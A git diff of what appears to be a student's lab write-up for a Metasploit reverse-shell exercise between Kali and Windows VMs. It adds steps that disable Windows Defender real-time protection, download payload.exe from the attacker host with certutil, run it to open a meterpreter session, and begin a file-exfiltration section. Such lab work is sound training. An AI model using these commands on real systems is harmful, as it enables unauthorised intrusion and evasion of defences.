@@ -317,6 +317,9 @@ set LHOST 10.0.17.25
 set LPORT 5555
 exploit
 ```
+* Output Screenshot:
+<img width="669" height="256" alt="image" src="https://github.com/user-attachments/assets/eee5d943-f226-4a7c-b0a2-068c818230d7" />
+
 * After exploit: Leave that terminal alone, it needs to stay running
 
 3. Get `payload.exe` onto the Windows VM: 
@@ -329,7 +332,27 @@ python3 -m http.server 8000
 ```
 Add-MpPreference -ExclusionPath "C:\temp"
 ```
-5. Now on the Windows VM, as champuser, open a Command Prompt and pull it down:
+5. **Turn off Real-Time Protections via Windows Security**
+6. Now on the Windows VM, as champuser, open a Command Prompt and pull it down:
 ```
 certutil -urlcache -f http://10.0.17.25:8000/payload.exe payload.exe
 ```
+* Output Screenshot:
+<img width="926" height="263" alt="image" src="https://github.com/user-attachments/assets/61f78496-b80a-4ada-a8fa-1a3eeceb7aa6" />
+
+7. In Command Prompt run the payload and catch the session:
+```
+C:\temp\payload.exe
+```
+* It'll look like nothing happened that's correct, it runs silently. Flip back to my Kali listener terminal and within a few seconds I should see:
+<img width="699" height="326" alt="image" src="https://github.com/user-attachments/assets/0e5cf5d7-df48-4633-8cc8-324f00f7bb51" />
+
+8. In a `meterpreter >` prompt. To confirm I'm really on the Windows box, run:
+```
+sysinfo
+```
+* Output Screenshot:
+<img width="508" height="186" alt="image" src="https://github.com/user-attachments/assets/7ea6b512-1af4-4c79-a302-dbc9d334427d" />
+
+### Part B: File Exfiltration
+1. 
